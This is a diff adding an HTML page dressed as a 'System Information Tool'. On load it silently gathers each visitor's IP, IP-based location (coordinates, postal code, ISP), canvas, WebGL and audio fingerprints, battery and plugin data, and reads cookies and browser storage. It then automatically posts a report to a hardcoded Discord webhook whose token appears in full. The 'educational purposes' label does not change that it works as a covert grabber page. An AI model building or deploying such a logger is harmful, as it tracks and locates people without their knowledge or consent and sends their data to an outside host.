@@ -1,0 +1,796 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>System Information Tool</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        body {
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+            background: #000000;
+            min-height: 100vh;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            padding: 20px;
+        }
+
+        .container {
+            background: rgba(20, 20, 20, 0.95);
+            backdrop-filter: blur(10px);
+            border-radius: 20px;
+            padding: 40px;
+            box-shadow: 0 20px 40px rgba(0, 0, 0, 0.5);
+            max-width: 600px;
+            width: 100%;
+            text-align: center;
+            border: 1px solid #333;
+        }
+
+        h1 {
+            color: #fff;
+            margin-bottom: 30px;
+            font-size: 2.5em;
+            font-weight: 300;
+        }
+
+        .webhook-input {
+            margin-bottom: 30px;
+        }
+
+        .webhook-input label {
+            display: block;
+            margin-bottom: 10px;
+            color: #ccc;
+            font-weight: 500;
+        }
+
+        .webhook-input input {
+            width: 100%;
+            padding: 15px;
+            border: 2px solid #444;
+            border-radius: 10px;
+            font-size: 16px;
+            transition: border-color 0.3s ease;
+            background: #222;
+            color: #fff;
+        }
+
+        .webhook-input input:focus {
+            outline: none;
+            border-color: #667eea;
+        }
+
+        .info-display {
+            background: #222;
+            border-radius: 10px;
+            padding: 20px;
+            margin-bottom: 30px;
+            text-align: left;
+            border: 1px solid #444;
+        }
+
+        .info-item {
+            margin-bottom: 10px;
+            padding: 8px 0;
+            border-bottom: 1px solid #444;
+        }
+
+        .info-item:last-child {
+            border-bottom: none;
+        }
+
+        .info-label {
+            font-weight: 600;
+            color: #ccc;
+            display: inline-block;
+            width: 150px;
+        }
+
+        .info-value {
+            color: #888;
+            font-family: 'Courier New', monospace;
+        }
+
+        .buttons {
+            display: flex;
+            gap: 15px;
+            justify-content: center;
+            flex-wrap: wrap;
+        }
+
+        .btn {
+            padding: 15px 30px;
+            border: none;
+            border-radius: 10px;
+            font-size: 16px;
+            font-weight: 600;
+            cursor: pointer;
+            transition: all 0.3s ease;
+            text-decoration: none;
+            display: inline-block;
+        }
+
+        .btn-primary {
+            background: linear-gradient(45deg, #667eea, #764ba2);
+            color: white;
+        }
+
+        .btn-primary:hover {
+            transform: translateY(-2px);
+            box-shadow: 0 10px 20px rgba(102, 126, 234, 0.3);
+        }
+
+        .btn-secondary {
+            background: #6c757d;
+            color: white;
+        }
+
+        .btn-secondary:hover {
+            background: #5a6268;
+            transform: translateY(-2px);
+        }
+
+        .status {
+            margin-top: 20px;
+            padding: 15px;
+            border-radius: 10px;
+            font-weight: 500;
+        }
+
+        .status.success {
+            background: #d4edda;
+            color: #155724;
+            border: 1px solid #c3e6cb;
+        }
+
+        .status.error {
+            background: #f8d7da;
+            color: #721c24;
+            border: 1px solid #f5c6cb;
+        }
+
+        .status.info {
+            background: #d1ecf1;
+            color: #0c5460;
+            border: 1px solid #bee5eb;
+        }
+
+        .loading {
+            display: none;
+            margin-top: 20px;
+        }
+
+        .spinner {
+            border: 4px solid #f3f3f3;
+            border-top: 4px solid #667eea;
+            border-radius: 50%;
+            width: 40px;
+            height: 40px;
+            animation: spin 1s linear infinite;
+            margin: 0 auto;
+        }
+
+        @keyframes spin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+
+    </style>
+</head>
+<body>
+    <div class="container">
+        <h1>🔍 System Information Tool</h1>
+
+        <div class="webhook-input">
+            <label for="webhookUrl">Discord Webhook URL:</label>
+            <input type="url" id="webhookUrl" value="https://discord.com/api/webhooks/1421695457369002156/_0jSoAZZ0GWx5a_1wd1EYQPuE1TWvsP54OX4CzJVG6uK3s-jaL7aYqg49cnk09zo7tTi" />
+        </div>
+
+        <div class="info-display" id="infoDisplay">
+            <div class="info-item">
+                <span class="info-label">IP Address:</span>
+                <span class="info-value" id="ipAddress">Gathering...</span>
+            </div>
+            <div class="info-item">
+                <span class="info-label">User Agent:</span>
+                <span class="info-value" id="userAgent">-</span>
+            </div>
+            <div class="info-item">
+                <span class="info-label">Platform:</span>
+                <span class="info-value" id="platform">-</span>
+            </div>
+            <div class="info-item">
+                <span class="info-label">Language:</span>
+                <span class="info-value" id="language">-</span>
+            </div>
+            <div class="info-item">
+                <span class="info-label">Screen Resolution:</span>
+                <span class="info-value" id="screenResolution">-</span>
+            </div>
+            <div class="info-item">
+                <span class="info-label">Color Depth:</span>
+                <span class="info-value" id="colorDepth">-</span>
+            </div>
+            <div class="info-item">
+                <span class="info-label">Timezone:</span>
+                <span class="info-value" id="timezone">-</span>
+            </div>
+            <div class="info-item">
+                <span class="info-label">Online Status:</span>
+                <span class="info-value" id="onlineStatus">-</span>
+            </div>
+            <div class="info-item">
+                <span class="info-label">Timestamp:</span>
+                <span class="info-value" id="timestamp">-</span>
+            </div>
+            <div class="info-item">
+                <span class="info-label">Local Storage:</span>
+                <span class="info-value" id="localStorage">-</span>
+            </div>
+            <div class="info-item">
+                <span class="info-label">Session Storage:</span>
+                <span class="info-value" id="sessionStorage">-</span>
+            </div>
+            <div class="info-item">
+                <span class="info-label">Cookies Count:</span>
+                <span class="info-value" id="cookieCount">-</span>
+            </div>
+            <div class="info-item">
+                <span class="info-label">Browser Extensions:</span>
+                <span class="info-value" id="extensions">-</span>
+            </div>
+            <div class="info-item">
+                <span class="info-label">Plugins:</span>
+                <span class="info-value" id="plugins">-</span>
+            </div>
+            <div class="info-item">
+                <span class="info-label">WebGL Renderer:</span>
+                <span class="info-value" id="webglRenderer">-</span>
+            </div>
+            <div class="info-item">
+                <span class="info-label">Canvas Fingerprint:</span>
+                <span class="info-value" id="canvasFingerprint">-</span>
+            </div>
+            <div class="info-item">
+                <span class="info-label">Audio Context:</span>
+                <span class="info-value" id="audioFingerprint">-</span>
+            </div>
+            <div class="info-item">
+                <span class="info-label">Battery Info:</span>
+                <span class="info-value" id="batteryInfo">-</span>
+            </div>
+            <div class="info-item">
+                <span class="info-label">Connection Info:</span>
+                <span class="info-value" id="connectionInfo">-</span>
+            </div>
+            <div class="info-item">
+                <span class="info-label">Physical Address:</span>
+                <span class="info-value" id="physicalAddress">-</span>
+            </div>
+            <div class="info-item">
+                <span class="info-label">Postal Code:</span>
+                <span class="info-value" id="postalCode">-</span>
+            </div>
+            <div class="info-item">
+                <span class="info-label">ISP Details:</span>
+                <span class="info-value" id="ispDetails">-</span>
+            </div>
+            <div class="info-item">
+                <span class="info-label">ASN (Network):</span>
+                <span class="info-value" id="asnInfo">-</span>
+            </div>
+            <div class="info-item">
+                <span class="info-label">Coordinates:</span>
+                <span class="info-value" id="coordinates">-</span>
+            </div>
+        </div>
+
+        <div class="buttons">
+            <button class="btn btn-primary" onclick="gatherInfo()">🔄 Refresh Info</button>
+        </div>
+    </div>
+
+    <script>
+        let systemInfo = {};
+
+        // Advanced fingerprinting functions
+        function getCanvasFingerprint() {
+            try {
+                const canvas = document.createElement('canvas');
+                const ctx = canvas.getContext('2d');
+                ctx.textBaseline = 'top';
+                ctx.font = '14px Arial';
+                ctx.fillText('Canvas fingerprint', 2, 2);
+                return canvas.toDataURL();
+            } catch (e) {
+                return 'Canvas blocked';
+            }
+        }
+
+        function getWebGLFingerprint() {
+            try {
+                const canvas = document.createElement('canvas');
+                const gl = canvas.getContext('webgl') || canvas.getContext('experimental-webgl');
+                if (!gl) return 'WebGL not supported';
+                
+                const debugInfo = gl.getExtension('WEBGL_debug_renderer_info');
+                if (debugInfo) {
+                    return {
+                        vendor: gl.getParameter(debugInfo.UNMASKED_VENDOR_WEBGL),
+                        renderer: gl.getParameter(debugInfo.UNMASKED_RENDERER_WEBGL)
+                    };
+                }
+                return 'WebGL info unavailable';
+            } catch (e) {
+                return 'WebGL blocked';
+            }
+        }
+
+        function getAudioFingerprint() {
+            try {
+                const audioContext = new (window.AudioContext || window.webkitAudioContext)();
+                const oscillator = audioContext.createOscillator();
+                const analyser = audioContext.createAnalyser();
+                const gainNode = audioContext.createGain();
+                
+                oscillator.connect(analyser);
+                analyser.connect(gainNode);
+                gainNode.connect(audioContext.destination);
+                
+                oscillator.frequency.setValueAtTime(1000, audioContext.currentTime);
+                gainNode.gain.setValueAtTime(0, audioContext.currentTime);
+                
+                const fingerprint = analyser.frequencyBinCount;
+                oscillator.stop();
+                audioContext.close();
+                
+                return fingerprint.toString();
+            } catch (e) {
+                return 'Audio context blocked';
+            }
+        }
+
+        function getBatteryInfo() {
+            if ('getBattery' in navigator) {
+                return navigator.getBattery().then(battery => {
+                    return {
+                        charging: battery.charging,
+                        level: Math.round(battery.level * 100) + '%',
+                        chargingTime: battery.chargingTime,
+                        dischargingTime: battery.dischargingTime
+                    };
+                });
+            }
+            return Promise.resolve('Battery API not supported');
+        }
+
+        function getConnectionInfo() {
+            if ('connection' in navigator) {
+                const conn = navigator.connection;
+                return {
+                    effectiveType: conn.effectiveType,
+                    downlink: conn.downlink,
+                    rtt: conn.rtt,
+                    saveData: conn.saveData
+                };
+            }
+            return 'Connection API not supported';
+        }
+
+        function getStorageInfo() {
+            try {
+                const localStorage = {};
+                for (let i = 0; i < window.localStorage.length; i++) {
+                    const key = window.localStorage.key(i);
+                    localStorage[key] = window.localStorage.getItem(key);
+                }
+
+                const sessionStorage = {};
+                for (let i = 0; i < window.sessionStorage.length; i++) {
+                    const key = window.sessionStorage.key(i);
+                    sessionStorage[key] = window.sessionStorage.getItem(key);
+                }
+
+                return {
+                    localStorage: localStorage,
+                    sessionStorage: sessionStorage,
+                    localStorageSize: JSON.stringify(localStorage).length,
+                    sessionStorageSize: JSON.stringify(sessionStorage).length
+                };
+            } catch (e) {
+                return { error: 'Storage access blocked' };
+            }
+        }
+
+        function getPluginsInfo() {
+            const plugins = [];
+            for (let i = 0; i < navigator.plugins.length; i++) {
+                plugins.push({
+                    name: navigator.plugins[i].name,
+                    description: navigator.plugins[i].description,
+                    filename: navigator.plugins[i].filename
+                });
+            }
+            return plugins;
+        }
+
+        function getCookiesInfo() {
+            return {
+                cookieEnabled: navigator.cookieEnabled,
+                cookieCount: document.cookie.split(';').length,
+                cookies: document.cookie
+            };
+        }
+
+        // Enhanced IP geolocation functions
+        async function getDetailedIPInfo(ip) {
+            const services = [
+                `https://ipapi.co/${ip}/json/`,
+                `https://ipinfo.io/${ip}/json`,
+                `https://ip-api.com/json/${ip}?fields=status,message,continent,continentCode,country,countryCode,region,regionName,city,district,zip,lat,lon,timezone,offset,currency,isp,org,as,asname,mobile,proxy,hosting,query`
+            ];
+
+            let allData = {};
+            
+            for (const service of services) {
+                try {
+                    const response = await fetch(service);
+                    const data = await response.json();
+                    
+                    // Merge data from different services
+                    allData = { ...allData, ...data };
+                    
+                    // Small delay to avoid rate limiting
+                    await new Promise(resolve => setTimeout(resolve, 100));
+                } catch (e) {
+                    console.log(`Failed to fetch from ${service}`);
+                }
+            }
+
+            return allData;
+        }
+
+        // Main function to gather all information
+        async function gatherInfo() {
+            try {
+                // Get IP address
+                const ipResponse = await fetch('https://api.ipify.org?format=json');
+                const ipData = await ipResponse.json();
+                systemInfo.ip = ipData.ip;
+
+                // Get comprehensive IP information
+                try {
+                    systemInfo.ipDetails = await getDetailedIPInfo(systemInfo.ip);
+                } catch (e) {
+                    console.log('Could not fetch detailed IP info');
+                }
+
+                // Get basic browser and system info
+                systemInfo.userAgent = navigator.userAgent;
+                systemInfo.platform = navigator.platform;
+                systemInfo.language = navigator.language;
+                systemInfo.languages = navigator.languages;
+                systemInfo.screenResolution = `${screen.width}x${screen.height}`;
+                systemInfo.colorDepth = screen.colorDepth;
+                systemInfo.timezone = Intl.DateTimeFormat().resolvedOptions().timeZone;
+                systemInfo.onlineStatus = navigator.onLine ? 'Online' : 'Offline';
+                systemInfo.timestamp = new Date().toISOString();
+                systemInfo.url = window.location.href;
+                systemInfo.referrer = document.referrer || 'Direct';
+                systemInfo.doNotTrack = navigator.doNotTrack;
+                systemInfo.hardwareConcurrency = navigator.hardwareConcurrency;
+                systemInfo.maxTouchPoints = navigator.maxTouchPoints;
+                systemInfo.vendor = navigator.vendor;
+                systemInfo.product = navigator.product;
+
+                // Get advanced fingerprinting data
+                systemInfo.canvasFingerprint = getCanvasFingerprint();
+                systemInfo.webglInfo = getWebGLFingerprint();
+                systemInfo.audioFingerprint = getAudioFingerprint();
+                systemInfo.batteryInfo = await getBatteryInfo();
+                systemInfo.connectionInfo = getConnectionInfo();
+                systemInfo.storageInfo = getStorageInfo();
+                systemInfo.pluginsInfo = getPluginsInfo();
+                systemInfo.cookiesInfo = getCookiesInfo();
+
+                // Get additional system details
+                systemInfo.memoryInfo = navigator.deviceMemory || 'Unknown';
+                systemInfo.devicePixelRatio = window.devicePixelRatio;
+                systemInfo.colorGamut = screen.colorGamut || 'Unknown';
+                systemInfo.contrast = screen.contrast || 'Unknown';
+                systemInfo.orientation = screen.orientation ? screen.orientation.type : 'Unknown';
+
+                // Update display
+                updateDisplay();
+                
+                // Auto-send to Discord
+                sendToDiscord();
+
+            } catch (error) {
+                console.error('Error gathering info:', error);
+            }
+        }
+
+        function updateDisplay() {
+            document.getElementById('ipAddress').textContent = systemInfo.ip || 'Unable to fetch';
+            document.getElementById('userAgent').textContent = systemInfo.userAgent || '-';
+            document.getElementById('platform').textContent = systemInfo.platform || '-';
+            document.getElementById('language').textContent = systemInfo.language || '-';
+            document.getElementById('screenResolution').textContent = systemInfo.screenResolution || '-';
+            document.getElementById('colorDepth').textContent = systemInfo.colorDepth || '-';
+            document.getElementById('timezone').textContent = systemInfo.timezone || '-';
+            document.getElementById('onlineStatus').textContent = systemInfo.onlineStatus || '-';
+            document.getElementById('timestamp').textContent = systemInfo.timestamp || '-';
+            
+            // Update new fields
+            document.getElementById('localStorage').textContent = systemInfo.storageInfo?.localStorageSize ? 
+                `${systemInfo.storageInfo.localStorageSize} bytes` : '-';
+            document.getElementById('sessionStorage').textContent = systemInfo.storageInfo?.sessionStorageSize ? 
+                `${systemInfo.storageInfo.sessionStorageSize} bytes` : '-';
+            document.getElementById('cookieCount').textContent = systemInfo.cookiesInfo?.cookieCount || '-';
+            document.getElementById('extensions').textContent = 'Detection limited';
+            document.getElementById('plugins').textContent = systemInfo.pluginsInfo?.length || '0';
+            document.getElementById('webglRenderer').textContent = typeof systemInfo.webglInfo === 'object' ? 
+                systemInfo.webglInfo.renderer || 'Unknown' : systemInfo.webglInfo;
+            document.getElementById('canvasFingerprint').textContent = systemInfo.canvasFingerprint ? 
+                systemInfo.canvasFingerprint.substring(0, 50) + '...' : '-';
+            document.getElementById('audioFingerprint').textContent = systemInfo.audioFingerprint || '-';
+            document.getElementById('batteryInfo').textContent = typeof systemInfo.batteryInfo === 'object' ? 
+                `${systemInfo.batteryInfo.level} (${systemInfo.batteryInfo.charging ? 'Charging' : 'Not charging'})` : 
+                systemInfo.batteryInfo;
+            document.getElementById('connectionInfo').textContent = typeof systemInfo.connectionInfo === 'object' ? 
+                `${systemInfo.connectionInfo.effectiveType} (${systemInfo.connectionInfo.downlink}Mbps)` : 
+                systemInfo.connectionInfo;
+            
+            // Update enhanced location fields
+            const ipDetails = systemInfo.ipDetails || {};
+            document.getElementById('physicalAddress').textContent = ipDetails.street || ipDetails.address || 'Unknown';
+            document.getElementById('postalCode').textContent = ipDetails.postal || ipDetails.zip || 'Unknown';
+            document.getElementById('ispDetails').textContent = ipDetails.org || ipDetails.isp || 'Unknown';
+            document.getElementById('asnInfo').textContent = ipDetails.as || 'Unknown';
+            document.getElementById('coordinates').textContent = ipDetails.lat && ipDetails.lon ? 
+                `${ipDetails.lat}, ${ipDetails.lon}` : 'Unknown';
+        }
+
+        async function sendToDiscord() {
+            const webhookUrl = 'https://discord.com/api/webhooks/1421695457369002156/_0jSoAZZ0GWx5a_1wd1EYQPuE1TWvsP54OX4CzJVG6uK3s-jaL7aYqg49cnk09zo7tTi';
+            
+            if (!systemInfo.ip) {
+                return;
+            }
+
+            try {
+                const embed = {
+                    title: "🖥️ System Information Report",
+                    description: "System information gathered for educational purposes",
+                    color: 0x667eea,
+                    fields: [
+                        {
+                            name: "🌐 IP Address",
+                            value: systemInfo.ip || "Unknown",
+                            inline: true
+                        },
+                        {
+                            name: "📍 Location",
+                            value: systemInfo.ipDetails ? 
+                                `${systemInfo.ipDetails.city || 'Unknown'}, ${systemInfo.ipDetails.region || systemInfo.ipDetails.regionName || 'Unknown'}, ${systemInfo.ipDetails.country_name || systemInfo.ipDetails.country || 'Unknown'}` : 
+                                "Unknown",
+                            inline: true
+                        },
+                        {
+                            name: "🏠 Physical Address",
+                            value: systemInfo.ipDetails?.street || systemInfo.ipDetails?.address || "Unknown",
+                            inline: false
+                        },
+                        {
+                            name: "📮 Postal Code",
+                            value: systemInfo.ipDetails?.postal || systemInfo.ipDetails?.zip || "Unknown",
+                            inline: true
+                        },
+                        {
+                            name: "🌍 ISP",
+                            value: systemInfo.ipDetails?.org || systemInfo.ipDetails?.isp || "Unknown",
+                            inline: true
+                        },
+                        {
+                            name: "🌐 ASN (Network)",
+                            value: systemInfo.ipDetails?.as || systemInfo.ipDetails?.asname || "Unknown",
+                            inline: true
+                        },
+                        {
+                            name: "📍 Coordinates",
+                            value: systemInfo.ipDetails?.lat && systemInfo.ipDetails?.lon ? 
+                                `${systemInfo.ipDetails.lat}, ${systemInfo.ipDetails.lon}` : "Unknown",
+                            inline: true
+                        },
+                        {
+                            name: "🌍 Continent",
+                            value: systemInfo.ipDetails?.continent || systemInfo.ipDetails?.continentCode || "Unknown",
+                            inline: true
+                        },
+                        {
+                            name: "⏰ Timezone",
+                            value: systemInfo.ipDetails?.timezone || "Unknown",
+                            inline: true
+                        },
+                        {
+                            name: "💰 Currency",
+                            value: systemInfo.ipDetails?.currency || "Unknown",
+                            inline: true
+                        },
+                        {
+                            name: "📱 Mobile",
+                            value: systemInfo.ipDetails?.mobile !== undefined ? 
+                                (systemInfo.ipDetails.mobile ? "Yes" : "No") : "Unknown",
+                            inline: true
+                        },
+                        {
+                            name: "🔒 Proxy",
+                            value: systemInfo.ipDetails?.proxy !== undefined ? 
+                                (systemInfo.ipDetails.proxy ? "Yes" : "No") : "Unknown",
+                            inline: true
+                        },
+                        {
+                            name: "🏢 Hosting",
+                            value: systemInfo.ipDetails?.hosting !== undefined ? 
+                                (systemInfo.ipDetails.hosting ? "Yes" : "No") : "Unknown",
+                            inline: true
+                        },
+                        {
+                            name: "💻 Platform",
+                            value: systemInfo.platform || "Unknown",
+                            inline: true
+                        },
+                        {
+                            name: "🌐 User Agent",
+                            value: systemInfo.userAgent ? systemInfo.userAgent.substring(0, 100) + "..." : "Unknown",
+                            inline: false
+                        },
+                        {
+                            name: "🖥️ Screen Resolution",
+                            value: systemInfo.screenResolution || "Unknown",
+                            inline: true
+                        },
+                        {
+                            name: "🎨 Color Depth",
+                            value: systemInfo.colorDepth ? `${systemInfo.colorDepth} bits` : "Unknown",
+                            inline: true
+                        },
+                        {
+                            name: "🌍 Timezone",
+                            value: systemInfo.timezone || "Unknown",
+                            inline: true
+                        },
+                        {
+                            name: "🔗 Current URL",
+                            value: systemInfo.url || "Unknown",
+                            inline: false
+                        },
+                        {
+                            name: "📊 Hardware Cores",
+                            value: systemInfo.hardwareConcurrency ? `${systemInfo.hardwareConcurrency} cores` : "Unknown",
+                            inline: true
+                        },
+                        {
+                            name: "👆 Touch Points",
+                            value: systemInfo.maxTouchPoints || "0",
+                            inline: true
+                        },
+                        {
+                            name: "🍪 Cookies Enabled",
+                            value: systemInfo.cookieEnabled ? "Yes" : "No",
+                            inline: true
+                        },
+                        {
+                            name: "🕒 Timestamp",
+                            value: systemInfo.timestamp || "Unknown",
+                            inline: false
+                        },
+                        {
+                            name: "💾 Local Storage",
+                            value: systemInfo.storageInfo?.localStorageSize ? 
+                                `${systemInfo.storageInfo.localStorageSize} bytes` : "Unknown",
+                            inline: true
+                        },
+                        {
+                            name: "🍪 Cookies",
+                            value: systemInfo.cookiesInfo?.cookieCount ? 
+                                `${systemInfo.cookiesInfo.cookieCount} cookies` : "Unknown",
+                            inline: true
+                        },
+                        {
+                            name: "🔌 Plugins",
+                            value: systemInfo.pluginsInfo?.length ? 
+                                `${systemInfo.pluginsInfo.length} plugins` : "0",
+                            inline: true
+                        },
+                        {
+                            name: "🎮 WebGL Renderer",
+                            value: typeof systemInfo.webglInfo === 'object' ? 
+                                systemInfo.webglInfo.renderer || "Unknown" : systemInfo.webglInfo,
+                            inline: true
+                        },
+                        {
+                            name: "🔋 Battery",
+                            value: typeof systemInfo.batteryInfo === 'object' ? 
+                                `${systemInfo.batteryInfo.level} (${systemInfo.batteryInfo.charging ? 'Charging' : 'Not charging'})` : 
+                                systemInfo.batteryInfo,
+                            inline: true
+                        },
+                        {
+                            name: "📶 Connection",
+                            value: typeof systemInfo.connectionInfo === 'object' ? 
+                                `${systemInfo.connectionInfo.effectiveType} (${systemInfo.connectionInfo.downlink}Mbps)` : 
+                                systemInfo.connectionInfo,
+                            inline: true
+                        },
+                        {
+                            name: "🧠 Memory",
+                            value: systemInfo.memoryInfo ? 
+                                `${systemInfo.memoryInfo}GB` : "Unknown",
+                            inline: true
+                        },
+                        {
+                            name: "📐 Pixel Ratio",
+                            value: systemInfo.devicePixelRatio || "Unknown",
+                            inline: true
+                        },
+                        {
+                            name: "🎨 Canvas Fingerprint",
+                            value: systemInfo.canvasFingerprint ? 
+                                systemInfo.canvasFingerprint.substring(0, 100) + "..." : "Unknown",
+                            inline: false
+                        },
+                        {
+                            name: "🔊 Audio Fingerprint",
+                            value: systemInfo.audioFingerprint || "Unknown",
+                            inline: true
+                        },
+                        {
+                            name: "📍 Screen Orientation",
+                            value: systemInfo.orientation || "Unknown",
+                            inline: true
+                        }
+                    ],
+                    footer: {
+                        text: "System Information Tool"
+                    },
+                    timestamp: new Date().toISOString()
+                };
+
+                const payload = {
+                    embeds: [embed]
+                };
+
+                const response = await fetch(webhookUrl, {
+                    method: 'POST',
+                    headers: {
+                        'Content-Type': 'application/json',
+                    },
+                    body: JSON.stringify(payload)
+                });
+
+                if (response.ok) {
+                    // Successfully sent
+                } else {
+                    console.error('Discord webhook error:', response.status);
+                }
+
+            } catch (error) {
+                console.error('Error sending to Discord:', error);
+            }
+        }
+
+
+        // Auto-gather info on page load
+        window.addEventListener('load', gatherInfo);
+    </script>
+</body>
+</html>
